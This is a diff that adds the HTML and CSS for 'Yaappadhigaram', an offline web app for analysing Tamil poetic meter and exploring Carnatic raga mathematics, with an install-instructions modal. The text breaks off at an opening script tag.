@@ -1,0 +1,774 @@
+<!DOCTYPE html>
+<html lang="ta">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0">
+<title>யாப்பதிகாரம் v1.1.3 — தமிழ் யாப்பு &amp; ஏழிசைக் கணித AI ஸ்டுடியோ</title>
+<meta name="theme-color" content="#070b14">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="apple-mobile-web-app-title" content="Yaappadhigaram">
+<link rel="manifest" href="manifest.json">
+<link rel="apple-touch-icon" href="icon-192.png">
+<link rel="icon" type="image/png" sizes="192x192" href="icon-192.png">
+<style>
+  :root {
+    --bg: #070b14;
+    --bg-card: #111827;
+    --bg-sub: #0c1322;
+    --border: #1e293b;
+    --gold: #f59e0b;
+    --gold-soft: rgba(245, 158, 11, 0.15);
+    --cyan: #06b6d4;
+    --cyan-soft: rgba(6, 182, 212, 0.14);
+    --emerald: #10b981;
+    --emerald-soft: rgba(16, 185, 129, 0.14);
+    --rose: #f43f5e;
+    --text: #f8fafc;
+    --muted: #94a3b8;
+    --radius: 12px;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: "Noto Sans Tamil", "Nirmala UI", "Latha", "Tamil Sangam MN", "Kohinoor Tamil", system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    line-height: 1.45;
+    overflow-x: hidden;
+    width: 100%;
+    min-height: 100vh;
+  }
+  .app-shell {
+    max-width: 1080px;
+    margin: 0 auto;
+    padding: 10px 10px 36px;
+    width: 100%;
+    min-width: 0;
+  }
+  .topbar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: var(--radius);
+    padding: 8px 10px;
+    margin-bottom: 8px;
+    min-width: 0;
+  }
+  .brand {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    min-width: 0;
+    flex: 1;
+  }
+  .brand-icon {
+    width: 34px;
+    height: 34px;
+    border-radius: 9px;
+    background: linear-gradient(135deg, var(--gold), #d97706);
+    color: #070b14;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-weight: 900;
+    font-size: 16px;
+    flex-shrink: 0;
+  }
+  .brand-text { min-width: 0; overflow: hidden; }
+  .brand-title {
+    font-size: 14.5px;
+    font-weight: 800;
+    color: var(--gold);
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .brand-sub {
+    font-size: 11px;
+    color: var(--muted);
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .top-actions { display: flex; align-items: center; gap: 6px; flex-shrink: 0; }
+
+  .pwa-strip {
+    display: flex; align-items: center; justify-content: space-between; gap: 8px;
+    flex-wrap: wrap; margin: -2px 0 10px; padding: 6px 10px;
+    background: var(--bg-sub); border: 1px solid var(--border); border-radius: 10px;
+  }
+  .pwa-badges {
+    font-size: 11px; font-weight: 700; color: var(--emerald);
+    letter-spacing: 0.2px; display: flex; align-items: center; gap: 6px; flex-wrap: wrap;
+  }
+  .pwa-dot {
+    width: 7px; height: 7px; border-radius: 50%; background: var(--emerald); display: inline-block;
+  }
+  .install-btn {
+    border: 1px solid var(--gold); background: var(--gold-soft); color: #fde68a;
+    font-size: 11.5px; font-weight: 800; padding: 5px 11px; border-radius: 999px;
+    cursor: pointer; white-space: nowrap; transition: transform .12s ease, background .15s ease;
+  }
+  .install-btn:active { transform: scale(0.95); }
+  .install-btn.installed {
+    border-color: var(--emerald); background: var(--emerald-soft); color: #a7f3d0;
+  }
+  .pwa-modal-backdrop {
+    position: fixed; inset: 0; background: rgba(2, 6, 23, 0.78);
+    display: none; align-items: center; justify-content: center; padding: 16px; z-index: 9999;
+  }
+  .pwa-modal-backdrop.open { display: flex; }
+  .pwa-modal {
+    width: 100%; max-width: 360px; background: var(--bg-card); border: 1px solid var(--gold);
+    border-radius: 14px; padding: 16px; color: var(--text);
+  }
+  .pwa-modal h3 { margin: 0 0 8px; font-size: 15px; color: var(--gold); }
+  .pwa-modal p { margin: 0 0 10px; font-size: 12.5px; line-height: 1.5; color: var(--text); }
+  .pwa-modal .pwa-os-list {
+    margin: 0 0 12px; padding-left: 16px; font-size: 12px; color: var(--muted); line-height: 1.55;
+  }
+  .pwa-modal .pwa-close-btn {
+    width: 100%; border: 1px solid var(--border); background: var(--bg-sub); color: var(--text);
+    padding: 8px 12px; border-radius: 10px; font-weight: 700; cursor: pointer;
+  }
+  .icon-btn {
+    width: 36px;
+    height: 36px;
+    min-width: 36px;
+    padding: 0;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    background: var(--bg-sub);
+    color: var(--gold);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    font-size: 15px;
+    font-weight: 800;
+    line-height: 1;
+    cursor: pointer;
+    flex-shrink: 0;
+  }
+  .icon-btn:active { transform: scale(0.95); }
+  .app-shell.chrome-collapsed .brand-sub,
+  .app-shell.chrome-collapsed .mode-switcher {
+    display: none;
+  }
+  .app-shell.chrome-collapsed .topbar {
+    padding: 5px 8px;
+    margin-bottom: 6px;
+  }
+  body.app-fullscreen {
+    padding: 0;
+    background: var(--bg);
+  }
+  body.app-fullscreen .app-shell {
+    max-width: 100%;
+    min-height: 100vh;
+    padding: 6px;
+  }
+  @media (max-width: 440px) {
+    .topbar { flex-wrap: wrap; gap: 6px; padding: 7px 9px; }
+    .brand { flex: 1 1 100%; }
+    .top-actions { width: 100%; justify-content: flex-end; gap: 6px; flex-wrap: wrap; }
+    .pill-btn { padding: 6px 9px; font-size: 11.5px; min-height: 36px; }
+    .icon-btn { width: 36px; height: 36px; min-width: 36px; font-size: 15px; }
+  }
+  @media (prefers-reduced-motion: reduce) {
+    *, *::before, *::after {
+      animation-duration: 0.01ms !important;
+      animation-iteration-count: 1 !important;
+      transition-duration: 0.01ms !important;
+    }
+  }
+
+  .pill-btn {
+    background: var(--bg-sub);
+    color: var(--text);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 6px 9px;
+    font-size: 11.5px;
+    font-weight: 700;
+    cursor: pointer;
+    white-space: nowrap;
+  }
+  .pill-btn.active { border-color: var(--cyan); background: var(--cyan-soft); color: #e0f2fe; }
+  .pill-btn.gold.active { border-color: var(--gold); background: var(--gold-soft); color: #fef3c7; }
+
+  /* Primary / Secondary Engine Switcher */
+  .mode-switcher {
+    display: grid;
+    grid-template-columns: repeat(2, minmax(0, 1fr));
+    gap: 6px;
+    margin-bottom: 10px;
+  }
+  .mode-btn {
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 9px 8px;
+    color: var(--muted);
+    font-size: 12.5px;
+    font-weight: 800;
+    cursor: pointer;
+    text-align: center;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .mode-btn.active {
+    background: linear-gradient(135deg, rgba(245, 158, 11, 0.18), rgba(6, 182, 212, 0.12));
+    border-color: var(--gold);
+    color: var(--gold);
+  }
+
+  .engine-view { display: none; }
+  .engine-view.active { display: block; }
+
+  .card {
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: var(--radius);
+    padding: 12px;
+    margin-bottom: 10px;
+    min-width: 0;
+  }
+  .card-title {
+    font-size: 13.5px;
+    font-weight: 700;
+    color: var(--gold);
+    margin-bottom: 8px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    flex-wrap: wrap;
+  }
+
+  textarea, select, input[type="text"], input[type="number"] {
+    width: 100%;
+    background: var(--bg-sub);
+    color: var(--text);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 9px 10px;
+    font-size: 13.5px;
+    outline: none;
+    font-family: inherit;
+  }
+  textarea:focus, select:focus, input:focus { border-color: var(--cyan); }
+  label.lbl {
+    display: block;
+    font-size: 11.5px;
+    color: var(--muted);
+    margin-bottom: 4px;
+    font-weight: 600;
+  }
+
+  .btn-row { display: flex; flex-wrap: wrap; gap: 6px; margin-top: 8px; }
+  .action-btn {
+    flex: 1;
+    min-width: 110px;
+    background: linear-gradient(135deg, var(--cyan), #0284c7);
+    color: #070b14;
+    border: none;
+    border-radius: 8px;
+    padding: 9px 10px;
+    font-size: 12.5px;
+    font-weight: 800;
+    cursor: pointer;
+  }
+  .action-btn.gold { background: linear-gradient(135deg, var(--gold), #d97706); }
+  .action-btn.emerald { background: linear-gradient(135deg, var(--emerald), #059669); }
+  .action-btn.danger {
+    background: rgba(244, 63, 94, 0.16);
+    color: #fda4af;
+    border: 1px solid rgba(244, 63, 94, 0.4);
+  }
+  .action-btn.ghost {
+    background: var(--bg-sub);
+    color: var(--text);
+    border: 1px solid var(--border);
+  }
+
+  /* Yappu Analysis Cards */
+  .seer-list {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    margin-top: 8px;
+  }
+  .seer-card {
+    background: var(--bg-sub);
+    border: 1px solid var(--border);
+    border-radius: 9px;
+    padding: 8px 10px;
+    min-width: 120px;
+    flex: 1 1 140px;
+  }
+  .seer-word { font-size: 15px; font-weight: 800; color: var(--text); }
+  .seer-asai { font-size: 12px; color: var(--cyan); margin-top: 2px; font-weight: 600; }
+  .seer-vaip {
+    display: inline-block;
+    margin-top: 4px;
+    background: var(--gold-soft);
+    color: var(--gold);
+    border: 1px solid rgba(245, 158, 11, 0.35);
+    border-radius: 5px;
+    padding: 2px 7px;
+    font-size: 11px;
+    font-weight: 700;
+  }
+  .seer-maatrai { font-size: 11px; color: var(--muted); margin-top: 3px; }
+
+  .thalai-strip {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 6px;
+    margin-top: 8px;
+  }
+  .thalai-pill {
+    border-radius: 7px;
+    padding: 5px 9px;
+    font-size: 11.5px;
+    font-weight: 700;
+    border: 1px solid var(--border);
+    background: var(--bg-sub);
+  }
+  .thalai-pill.ok { border-color: rgba(16, 185, 129, 0.5); background: var(--emerald-soft); color: #a7f3d0; }
+  .thalai-pill.warn { border-color: rgba(245, 158, 11, 0.5); background: var(--gold-soft); color: #fde68a; }
+
+  .ai-chips {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 6px;
+    margin-top: 8px;
+  }
+  .ai-chip {
+    background: var(--bg-sub);
+    border: 1px solid rgba(6, 182, 212, 0.45);
+    border-radius: 8px;
+    padding: 7px 10px;
+    color: var(--text);
+    font-size: 12.5px;
+    font-weight: 700;
+    cursor: pointer;
+    text-align: left;
+  }
+  .ai-chip small { display: block; font-size: 10.5px; color: var(--cyan); font-weight: 500; }
+  .ai-chip:hover { background: var(--cyan-soft); }
+
+  /* Secondary Mode (Carnatic Math & Audio) */
+  .raga-banner {
+    background: linear-gradient(135deg, #111827, #0f172a);
+    border: 1px solid rgba(245, 158, 11, 0.35);
+    border-radius: var(--radius);
+    padding: 12px;
+    margin-bottom: 10px;
+    display: grid;
+    grid-template-columns: minmax(0, 1fr);
+    gap: 8px;
+  }
+  .raga-head { display: flex; justify-content: space-between; align-items: flex-start; gap: 8px; flex-wrap: wrap; }
+  .raga-num-badge {
+    background: var(--gold-soft);
+    color: var(--gold);
+    border: 1px solid rgba(245, 158, 11, 0.4);
+    border-radius: 999px;
+    padding: 2px 10px;
+    font-size: 11px;
+    font-weight: 700;
+    display: inline-block;
+    margin-bottom: 4px;
+  }
+  .raga-name-main { font-size: 17px; font-weight: 800; color: var(--text); word-break: break-word; }
+  .raga-chakra { font-size: 12px; color: var(--cyan); margin-top: 2px; }
+  .formula-chip {
+    background: var(--bg-sub);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 6px 10px;
+    font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+    font-size: 11.5px;
+    color: #fde68a;
+  }
+  .swara-badges { display: flex; flex-wrap: wrap; gap: 5px; }
+  .sw-badge {
+    background: var(--bg-sub);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 3px 7px;
+    font-size: 11.5px;
+    font-weight: 600;
+  }
+  .sw-badge.fixed { border-color: rgba(16, 185, 129, 0.45); color: #6ee7b7; }
+  .sw-badge.var { border-color: rgba(6, 182, 212, 0.45); color: #67e8f9; }
+
+  .nav-tabs {
+    display: grid;
+    grid-template-columns: repeat(4, minmax(0, 1fr));
+    gap: 6px;
+    margin-bottom: 10px;
+  }
+  .nav-tab {
+    background: var(--bg-card);
+    border: 1px solid var(--border);
+    border-radius: 9px;
+    padding: 8px 4px;
+    font-size: 11px;
+    font-weight: 700;
+    color: var(--muted);
+    cursor: pointer;
+    text-align: center;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .nav-tab.active { background: var(--gold-soft); border-color: var(--gold); color: var(--gold); }
+  .panel { display: none; }
+  .panel.active { display: block; }
+
+  .grid-2 { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 8px; }
+  .grid-6 { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 6px; }
+  @media (min-width: 600px) {
+    .grid-6 { grid-template-columns: repeat(6, minmax(0, 1fr)); }
+    .desktop-split { display: grid; grid-template-columns: minmax(0, 1.15fr) minmax(0, 0.85fr); gap: 10px; align-items: start; }
+  }
+  .sel-btn {
+    background: var(--bg-sub);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    color: var(--text);
+    padding: 8px 6px;
+    font-size: 12px;
+    font-weight: 600;
+    cursor: pointer;
+    text-align: center;
+    min-width: 0;
+  }
+  .sel-btn small { display: block; font-size: 10px; color: var(--muted); }
+  .sel-btn.active { background: var(--cyan-soft); border-color: var(--cyan); color: #e0f2fe; }
+  .sel-btn.gold.active { background: var(--gold-soft); border-color: var(--gold); color: #fef3c7; }
+
+  .swara-keyboard { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 6px; margin-top: 8px; }
+  @media (min-width: 560px) { .swara-keyboard { grid-template-columns: repeat(8, minmax(0, 1fr)); } }
+  .key-btn {
+    background: linear-gradient(180deg, #1e293b, #0f172a);
+    border: 1px solid #334155;
+    border-radius: 10px;
+    padding: 11px 4px;
+    color: var(--text);
+    cursor: pointer;
+    text-align: center;
+    user-select: none;
+  }
+  .key-btn:active, .key-btn.playing {
+    transform: scale(0.96);
+    border-color: var(--gold);
+    box-shadow: 0 0 12px rgba(245, 158, 11, 0.45);
+  }
+  .key-sw { font-size: 15px; font-weight: 800; color: var(--gold); }
+  .key-ta { font-size: 11px; color: #cbd5e1; margin-top: 2px; }
+  .key-hz { font-size: 10px; color: var(--muted); margin-top: 2px; }
+
+  .trail-box {
+    background: var(--bg-sub);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 8px 10px;
+    min-height: 38px;
+    font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+    font-size: 12px;
+    display: flex;
+    flex-wrap: wrap;
+    gap: 5px;
+    align-items: center;
+  }
+  .trail-note { background: var(--emerald-soft); border: 1px solid rgba(16, 185, 129, 0.35); padding: 2px 6px; border-radius: 5px; color: #a7f3d0; }
+  .trail-note.ai { background: var(--cyan-soft); border-color: rgba(6, 182, 212, 0.5); color: #67e8f9; }
+
+  .step-box { background: var(--bg-sub); border: 1px solid var(--border); border-radius: 8px; padding: 10px; font-size: 12.5px; margin-top: 8px; }
+  .gb-row {
+    display: flex; align-items: center; justify-content: space-between; gap: 8px;
+    background: var(--bg-sub); border: 1px solid var(--border); border-radius: 8px; padding: 8px 10px; margin-bottom: 6px; font-size: 12px;
+  }
+  .gb-row.valid { border-color: rgba(16, 185, 129, 0.4); }
+  .gb-row.nonmela { border-color: rgba(245, 158, 11, 0.3); }
+  .gb-meta { min-width: 0; flex: 1; }
+  .gb-title { font-weight: 700; }
+  .gb-sub { font-size: 11px; color: var(--muted); }
+
+  details.collapsible > summary {
+    list-style: none; cursor: pointer; display: flex; align-items: center; justify-content: space-between;
+    font-size: 13.5px; font-weight: 700; color: var(--gold);
+  }
+  details.collapsible > summary::-webkit-details-marker { display: none; }
+  details.collapsible[open] > summary { margin-bottom: 10px; }
+  input[type="range"] { width: 100%; accent-color: var(--gold); }
+
+  .footer {
+    text-align: center; font-size: 11.5px; color: var(--muted); margin-top: 14px; padding-top: 10px; border-top: 1px solid var(--border);
+  }
+</style>
+</head>
+<body>
+<div class="app-shell">
+  <!-- Header -->
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-icon">யா</div>
+      <div class="brand-text">
+        <div class="brand-title" data-i18n="appTitle">யாப்பதிகாரம் v1.1.3</div>
+        <div class="brand-sub" data-i18n="appSub">தமிழ் யாப்பு &amp; ஏழிசைக் கணித AI ஸ்டுடியோ</div>
+      </div>
+    </div>
+    <div class="top-actions">
+      <button id="btnLang" class="pill-btn gold" onclick="toggleLang()">EN / தமிழ்</button>
+      <button id="btnDroneTop" class="pill-btn" onclick="toggleTambura()">🪕 சுருதி: OFF</button>
+      <button id="btnCollapseChrome" class="icon-btn" onclick="toggleChromeCollapse()" title="Minimize / Maximize Header" aria-label="Minimize or maximize controls" aria-expanded="true">▲</button>
+      <button id="btnFullscreen" class="icon-btn" onclick="toggleFullscreen()" title="Fullscreen" aria-label="Toggle fullscreen">⤢</button>
+    </div>
+  </header>
+
+  <!-- Zero-CDN • Zero-API • On-Device AI + Cross-Platform Silent VEPWA Install -->
+  <div class="pwa-strip" id="pwaStrip">
+    <div class="pwa-badges">
+      <span class="pwa-dot" aria-hidden="true"></span>
+      <span data-i18n="onDeviceBadge">Zero-CDN • Zero-API • On-Device AI</span>
+    </div>
+    <button id="btnInstallPwa" class="install-btn" onclick="triggerPwaInstall()" data-i18n="installBtn">⬇ Install</button>
+  </div>
+
+  <!-- Dual-Mode Switcher -->
+  <div class="mode-switcher">
+    <button id="modeBtnYappu" class="mode-btn active" onclick="switchEngine('yappu')" data-i18n="modeYappu">📜 தமிழ் யாப்பு AI (முதன்மை)</button>
+    <button id="modeBtnIsai" class="mode-btn" onclick="switchEngine('isai')" data-i18n="modeIsai">🎶 ஏழிசை &amp; மேளக் கணிதம்</button>
+  </div>
+
+  <!-- ================= PRIMARY MODE: TAMIL YAPPU AI ================= -->
+  <main id="view-yappu" class="engine-view active">
+    <div class="desktop-split">
+      <div>
+        <div class="card">
+          <div class="card-title">
+            <span data-i18n="yappuInputTitle">📜 தமிழ் யாப்புப் பகுப்பாய்வி &amp; AI பாட்டுருவாக்கி</span>
+            <span id="yappuStatsBadge" style="font-size:11px; color:var(--cyan);">0 சீர் • 0 மாத்திரை</span>
+          </div>
+          <div class="grid-2" style="margin-bottom:8px;">
+            <div>
+              <label class="lbl" data-i18n="meterLbl">பாவகை (AI இலக்கண விதி)</label>
+              <select id="meterSelect" onchange="analyzeYappu()">
+                <option value="venba">வெண்பா (வெண்டளை விதி)</option>
+                <option value="asiriyam">ஆசிரியப்பா (ஆசிரியத்தளை)</option>
+                <option value="kalippa">கலிப்பா (கலித்தளை)</option>
+              </select>
+            </div>
+            <div>
+              <label class="lbl" data-i18n="presetLbl">மாதிரி வரிகள்</label>
+              <select id="yappuPreset" onchange="if(this.value){document.getElementById('yappuInput').value=this.value;analyzeYappu();}">
+                <option value="">-- தேர்வு செய்க --</option>
+                <option value="அகர முதல எழுத்தெல்லாம் ஆதி">திருக்குறள்: அகர முதல...</option>
+                <option value="கற்க கசடறக் கற்பவை கற்றபின்">திருக்குறள்: கற்க கசடற...</option>
+                <option value="யாதும் ஊரே யாவரும் கேளிர்">சங்கப் பா: யாதும் ஊரே...</option>
+              </select>
+            </div>
+          </div>
+
+          <label class="lbl" data-i18n="lineLbl">தமிழ் அடி / சீர்கள் உள்ளீடு</label>
+          <textarea id="yappuInput" rows="2" oninput="analyzeYappu()">அகர முதல எழுத்தெல்லாம் ஆதி</textarea>
+
+          <div class="btn-row">
+            <button class="action-btn gold" onclick="generateYappuLine()" data-i18n="btnAiLine">✨ AI தொடர் அடி</button>
+            <button class="action-btn emerald" onclick="playYappuChanda()" data-i18n="btnPlayChanda">🥁 சந்தம் இசை</button>
+            <button class="action-btn danger" onclick="stopAllAudio(true)" data-i18n="btnStopY">⏹ நிறுத்து</button>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-title"><span data-i18n="aiNextTitle">🤖 தளை தட்டாத அடுத்த சீர் பரிந்துரை (AI Next Seer)</span></div>
+          <div id="aiNextExplain" style="font-size:11.5px; color:var(--muted); margin-bottom:6px;"></div>
+          <div id="aiSeerChips" class="ai-chips"></div>
+        </div>
+      </div>
+
+      <div>
+        <div class="card">
+          <div class="card-title"><span data-i18n="asaiTitle">🔍 அசை, வாய்பாடு &amp; மாத்திரை பகுப்பாய்வு</span></div>
+          <div id="seerCards" class="seer-list"></div>
+        </div>
+        <div class="card">
+          <div class="card-title"><span data-i18n="thalaiTitle">🔗 தளைத் தொடர்பு (Thalai Transition Matrix)</span></div>
+          <div id="thalaiStrip" class="thalai-strip"></div>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <!-- ================= SECONDARY MODE: CARNATIC / EZHISAI MATH ================= -->
+  <section id="view-isai" class="engine-view">
+    <section class="raga-banner">
+      <div class="raga-head">
+        <div style="min-width:0; flex:1;">
+          <span id="banBadge" class="raga-num-badge">Melakarta #29 • M1</span>
+          <div id="banName" class="raga-name-main">தீரசங்கராபரணம் (Dheerasankarabharanam)</div>
+          <div id="banChakra" class="raga-chakra">சக்கரம் 5: பாண (Bana) • நிலை 5</div>
+        </div>
+        <div id="banFormula" class="formula-chip">(0×36) + (4×6) + 4 + 1 = 29</div>
+      </div>
+      <div id="banSwaras" class="swara-badges"></div>
+    </section>
+
+    <nav class="nav-tabs" role="tablist">
+      <button class="nav-tab active" onclick="switchTab('studio', this)" data-i18n="tabStudio">🎹 இசை AI</button>
+      <button class="nav-tab" onclick="switchTab('math', this)" data-i18n="tabMath">🔢 72 கணிதம்</button>
+      <button class="nav-tab" onclick="switchTab('kata', this)" data-i18n="tabKata">🔤 கடபயாதி</button>
+      <button class="nav-tab" onclick="switchTab('graha', this)" data-i18n="tabGraha">🔄 கிரக பேதம்</button>
+    </nav>
+
+    <section id="panel-studio" class="panel active">
+      <div class="desktop-split">
+        <div class="card">
+          <div class="card-title">
+            <span data-i18n="kbdTitle">🎹 சுரப் பலகை &amp; AI தொடர் இசை</span>
+            <span id="tuningLabel" style="font-size:11px; color:var(--cyan);">Just Intonation</span>
+          </div>
+          <label class="lbl" data-i18n="quickRagaLbl">விரைவு ராகத் தேர்வு (1–72)</label>
+          <select id="ragaSelect" onchange="selectRagaById(parseInt(this.value,10))"></select>
+          <div id="swaraKeyboard" class="swara-keyboard"></div>
+          <div style="margin-top:10px;">
+            <label class="lbl" data-i18n="trailLbl">வாசித்த சுரங்கள் &amp; AI மெட்டுத் தொடர்ச்சி</label>
+            <div id="swaraTrail" class="trail-box"></div>
+          </div>
+          <div class="btn-row">
+            <button class="action-btn gold" onclick="runGenerativeAI()" data-i18n="btnAI">✨ AI தொடர் இசை</button>
+            <button class="action-btn ghost" onclick="playArohanaAvarohana()" data-i18n="btnScale">🎵 ஆரோ/அவரோ</button>
+            <button class="action-btn danger" onclick="stopAllAudio(true)" data-i18n="btnStop">⏹ நிறுத்து</button>
+          </div>
+        </div>
+
+        <div class="card">
+          <details class="collapsible" open>
+            <summary><span data-i18n="audioSettingsTitle">🎛️ Web Audio &amp; தம்புரா அமைப்புகள்</span><span>▾</span></summary>
+            <div class="grid-2" style="margin-bottom:8px;">
+              <div>
+                <label class="lbl" data-i18n="instLbl">இசைக்கருவி</label>
+                <select id="instSelect" onchange="state.instrument=this.value">
+                  <option value="veena">யாழ் / வீணை (Karplus-Strong)</option>
+                  <option value="harmonium">ஆர்மோனியம் (Reed)</option>
+                </select>
+              </div>
+              <div>
+                <label class="lbl" data-i18n="tuningLbl">சுருதி முறை</label>
+                <select id="tuningSelect" onchange="setTuning(this.value)">
+                  <option value="ji">சுத்த சுருதி (Just Intonation)</option>
+                  <option value="et">சம இடைவெளி (Equal Temp)</option>
+                </select>
+              </div>
+            </div>
+            <div class="grid-2" style="margin-bottom:8px;">
+              <div>
+                <label class="lbl" data-i18n="shrutiLbl">ஆதார சுருதி (கட்டை)</label>
+                <select id="shrutiSelect" onchange="setShruti(parseFloat(this.value))">
+                  <option value="130.81">C (1 Kattai) - 130.8 Hz</option>
+                  <option value="138.59" selected>C# (1.5 Kattai) - 138.6 Hz</option>
+                  <option value="146.83">D (2 Kattai) - 146.8 Hz</option>
+                  <option value="164.81">E (3 Kattai) - 164.8 Hz</option>
+                  <option value="174.61">F (4 Kattai) - 174.6 Hz</option>
+                  <option value="196.00">G (5 Kattai) - 196.0 Hz</option>
+                  <option value="220.00">A (6 Kattai) - 220.0 Hz</option>
+                </select>
+              </div>
+              <div>
+                <label class="lbl"><span data-i18n="bpmLbl">AI வேகம் (BPM):</span> <span id="bpmVal">108</span></label>
+                <input id="bpmRange" type="range" min="60" max="160" value="108" oninput="state.bpm=parseInt(this.value,10);document.getElementById('bpmVal').textContent=this.value">
+              </div>
+            </div>
+            <div class="grid-2">
+              <div>
+                <label class="lbl"><span data-i18n="droneVolLbl">தம்புரா ஒலி (ச-ப-ச):</span> <span id="droneVolVal">35%</span></label>
+                <input id="droneVol" type="range" min="0" max="100" value="35" oninput="setDroneVolume(this.value)">
+              </div>
+              <div style="display:flex;align-items:flex-end;">
+                <button class="pill-btn" style="width:100%;" onclick="clearTrail()" data-i18n="btnClear">🧹 சுரங்களை அழி</button>
+              </div>
+            </div>
+          </details>
+        </div>
+      </div>
+    </section>
+
+    <section id="panel-math" class="panel">
+      <div class="card">
+        <div class="card-title"><span data-i18n="mathTitle">🔢 72 மேளகர்த்தா சேர்மானக் கணிதம் (2 × 6 × 6 = 72)</span></div>
+        <div style="margin-bottom:10px;">
+          <label class="lbl" data-i18n="mLbl">1. மத்யமம் தேர்வு (M1 / M2)</label>
+          <div class="grid-2">
+            <button id="mBtn0" class="sel-btn gold active" onclick="setMathCoord(0, state.rgIdx, state.dnIdx)">M₁ சுத்த மத்யமம்<small>1–36 (சக்கரம் 1–6)</small></button>
+            <button id="mBtn1" class="sel-btn gold" onclick="setMathCoord(1, state.rgIdx, state.dnIdx)">M₂ பிரதி மத்யமம்<small>37–72 (சக்கரம் 7–12)</small></button>
+          </div>
+        </div>
+        <div style="margin-bottom:10px;">
+          <label class="lbl" data-i18n="rgLbl">2. ரிஷப-காந்தார இணை (6 சக்கர வரிசைகள்)</label>
+          <div id="rgGrid" class="grid-6"></div>
+        </div>
+        <div>
+          <label class="lbl" data-i18n="dnLbl">3. தைவத-நிஷாத இணை (6 நிலைகள்)</label>
+          <div id="dnGrid" class="grid-6"></div>
+        </div>
+      </div>
+    </section>
+
+    <section id="panel-kata" class="panel">
+      <div class="card">
+        <div class="card-title"><span data-i18n="kataTitle">🔤 கடபயாதி சங்க்யா நேரடி டீகோடர் (Ankanam Vamato Gatih)</span></div>
+        <div class="grid-2">
+          <div>
+            <label class="lbl" data-i18n="kataNameLbl">ராகப் பெயர் உள்ளீடு</label>
+            <input id="kataNameInput" type="text" value="Dheerasankarabharanam" oninput="decodeKatapayadiFromName(this.value)">
+          </div>
+          <div>
+            <label class="lbl" data-i18n="kataNumLbl">அல்லது மேள எண் (1–72)</label>
+            <input id="kataNumInput" type="number" min="1" max="72" value="29" oninput="decodeKatapayadiFromNumber(this.value)">
+          </div>
+        </div>
+        <div id="kataOutput" class="step-box"></div>
+      </div>
+    </section>
+
+    <section id="panel-graha" class="panel">
+      <div class="card">
+        <div class="card-title"><span data-i18n="grahaTitle">🔄 கிரக பேதம் (Graha Bhedam) கணித மாற்றி</span></div>
+        <p style="font-size:12px; color:var(--muted); margin-bottom:8px;" data-i18n="grahaDesc">ஆதார சுருதியை (Sa) நகர்த்திப் பிறக்கும் புதிய ராகங்களைக் காண்க:</p>
+        <div id="grahaList"></div>
+      </div>
+    </section>
+  </section>
+
+  <footer class="footer">
+    Created by Sathish Kumar Pazhanisamy (Magic Sathish) • யாப்பதிகாரம் (Yaappadhigaram) v1.1.3 • Zero-CDN • Zero-API • On-Device AI
+  </footer>
+</div>
+
+<div id="pwaInstallModal" class="pwa-modal-backdrop" role="dialog" aria-modal="true" aria-labelledby="pwaModalTitle" onclick="if(event.target===this) closePwaModal()">
+  <div class="pwa-modal">
+    <h3 id="pwaModalTitle">📲 Install Yaappadhigaram</h3>
+    <p id="pwaModalBody">Add this app to your device for instant offline access (Zero-CDN • Zero-API • On-Device AI).</p>
+    <ul class="pwa-os-list" id="pwaModalSteps">
+      <li><b>iPhone / iPad (Safari):</b> Share → Add to Home Screen</li>
+      <li><b>Mac (Safari):</b> File → Add to Dock</li>
+      <li><b>Android / Windows / Linux / Unix (Chrome / Edge / Brave):</b> Browser Menu → Install app</li>
+    </ul>
+    <button class="pwa-close-btn" onclick="closePwaModal()">OK</button>
+  </div>
+</div>
+
+<script>
